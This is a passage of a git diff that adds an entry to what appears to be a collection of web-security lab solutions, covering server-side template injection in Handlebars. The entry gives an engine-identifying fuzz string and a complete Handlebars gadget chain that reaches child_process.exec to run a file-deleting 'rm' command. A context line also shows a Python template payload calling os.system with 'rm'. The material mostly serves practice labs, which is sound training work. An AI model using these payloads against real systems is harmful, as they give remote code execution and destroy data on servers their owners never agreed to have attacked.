@@ -947,3 +947,39 @@ blog-post-author-display=user.name}}{%25+import+os+%25}{{os.system('rm%20/home/c
 ```
 
 ---
+
+### Server-side template injection in an unknown language with a documented exploit
+
+**Methodology:** Fuzz the `message` param with mixed template syntax to trigger an error that reveals the engine (Handlebars). Then use the documented Handlebars SSTI gadget chain (by @Zombiehelp54) to reach `require("child_process").exec()` for RCE. URL-encode it into the `message` parameter.
+
+**Payload(s):**
+
+Fuzz string to identify the engine:
+```
+${{<%[%'"}}%\
+```
+
+Handlebars RCE gadget chain (goes in `message`, URL-encoded):
+```
+wrtz{{#with "s" as |string|}}
+  {{#with "e"}}
+    {{#with split as |conslist|}}
+      {{this.pop}}
+      {{this.push (lookup string.sub "constructor")}}
+      {{this.pop}}
+      {{#with string.split as |codelist|}}
+        {{this.pop}}
+        {{this.push "return require('child_process').exec('rm /home/carlos/morale.txt');"}}
+        {{this.pop}}
+        {{#each conslist}}
+          {{#with (string.sub.apply 0 codelist)}}
+            {{this}}
+          {{/with}}
+        {{/each}}
+      {{/with}}
+    {{/with}}
+  {{/with}}
+{{/with}}
+```
+
+---
